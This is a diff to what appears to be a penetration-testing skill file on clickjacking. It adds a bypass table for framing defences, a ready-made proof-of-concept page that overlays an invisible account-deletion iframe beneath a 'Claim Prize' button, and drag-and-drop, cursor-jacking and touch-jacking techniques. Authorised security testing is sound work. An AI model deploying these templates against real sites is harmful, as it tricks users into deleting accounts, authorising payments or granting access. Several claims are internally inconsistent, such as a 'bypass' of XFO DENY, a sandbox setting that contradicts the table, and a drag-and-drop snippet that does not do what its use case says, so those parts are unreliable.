@@ -114,7 +114,118 @@ Flag any action skipped because it was irreversible or would affect another user
 - Note the exact request count and any browser that was not tested.
 - Keep raw evidence access restricted to the assessment team.
 
+## Advanced Techniques
+
+### Modern Defense Bypass Patterns
+
+| Defense | Bypass | Condition |
+|---|---|---|
+| `X-Frame-Options: ALLOWFROM` | Deprecated — browsers ignore it | Chrome, Firefox (never supported it) |
+| `X-Frame-Options: DENY` | CSP `frame-ancestors` overrides XFO | If CSP is misconfigured but XFO is correct |
+| `frame-ancestors 'self'` | `null` origin iframe (sandboxed, data:) | `<iframe sandbox="allow-scripts allow-forms" src="...">` |
+| `frame-ancestors https://*.target.com` | Subdomain takeover or XSS on any subdomain | XSS on `sub.target.com` → frame from there |
+| JavaScript frame-buster | `sandbox` attribute strips JS execution | `<iframe sandbox="allow-forms" src="...">` |
+| `SameSite=Lax` cookies | Top-level navigation clickjacking | Only blocks cross-site POST, not framed GET actions |
+| Double frame-buster check | `<iframe><iframe src="target">` | Nested frame may confuse `top !== self` check |
+
+### PoC Template
+
+```html
+<!DOCTYPE html>
+<html>
+<head><title>Clickjacking PoC</title></head>
+<body>
+<h1>Click the button below to claim your prize!</h1>
+<div style="position:relative; width:500px; height:400px;">
+  <!-- Decoy layer (visible) -->
+  <div style="position:absolute; top:0; left:0; z-index:1;
+              width:500px; height:400px; background:white;
+              opacity:1; pointer-events:none;">
+    <button style="position:absolute; top:185px; left:200px;
+                   padding:10px 20px; font-size:16px;">
+      Claim Prize
+    </button>
+  </div>
+  <!-- Target iframe (invisible, on top for clicks) -->
+  <iframe src="https://TARGET/settings/delete-account"
+          style="position:absolute; top:0; left:0; z-index:2;
+                 width:500px; height:400px; opacity:0.0001;
+                 border:none;"
+          sandbox="allow-scripts allow-same-origin allow-forms">
+  </iframe>
+</div>
+</body>
+</html>
+```
+
+### Drag-and-Drop Clickjacking
+
+Exploits the HTML5 Drag and Drop API to extract data across origins:
+
+```html
+<div id="drag" draggable="true"
+     ondragstart="event.dataTransfer.setData('text/plain','exploit')">
+  Drag this prize to the box
+</div>
+<iframe src="https://TARGET/settings" style="opacity:0.0001;
+  position:absolute; top:0; left:0; width:500px; height:400px;">
+</iframe>
+<!-- Victim drags visible element but drops into invisible iframe input -->
+```
+
+Use case: extract anti-CSRF tokens from framed pages by making the victim drag text from the target page into an attacker-controlled element.
+
+### Cursor-Jacking
+
+Hide the real cursor and show a fake one offset from the actual click position:
+
+```css
+body { cursor: none; }
+#fake-cursor {
+  position: fixed; pointer-events: none; z-index: 9999;
+  width: 20px; height: 20px;
+  background: url('cursor.png') no-repeat;
+  /* Offset: victim sees cursor 200px left of where it actually is */
+  transform: translate(-200px, 0);
+}
+```
+
+```javascript
+document.addEventListener('mousemove', e => {
+  document.getElementById('fake-cursor').style.left = e.clientX + 'px';
+  document.getElementById('fake-cursor').style.top = e.clientY + 'px';
+});
+```
+
+### Touch-Jacking (Mobile)
+
+Mobile browsers handle iframes and touch events differently:
+
+- **Tap-jacking:** Overlay transparent iframe over a "tap to continue" button in a game/app
+- **Long-press capture:** Invisible iframe captures long-press on a permission dialog
+- **Scroll-jacking:** Manipulate scroll position so the victim taps a hidden action after scrolling
+- **WebView framing:** Android WebView may ignore `X-Frame-Options` in certain configurations
+
+### Double-Clickjacking Chain
+
+For targets with click event handlers that require precise double-click timing, chain with the [double-clickjacking](../double-clickjacking/SKILL.md) skill which exploits the gap between mousedown events in a double-click sequence.
+
+### Severity Assessment
+
+| Scenario | Impact | Severity |
+|---|---|---|
+| Account deletion via single click | Destructive action | High |
+| Payment/transfer confirmation | Financial loss | High-Critical |
+| Admin action (enable/disable user) | Privilege abuse | High |
+| OAuth authorization grant | Account linking/ATO | High |
+| Email/password change | Account takeover chain | High |
+| Cookie consent/settings toggle | Privacy violation | Low-Medium |
+| Non-sensitive action (theme, language) | Minimal impact | Informational |
+| Like/follow/subscribe action | Spam | Low |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- PortSwigger Research — Clickjacking: https://portswigger.net/web-security/clickjacking
+- Paco Alcantara — DoubleClickjacking: https://paracyberbellum.io/doubleclickjacking-a-new-era-of-ui-redressing/
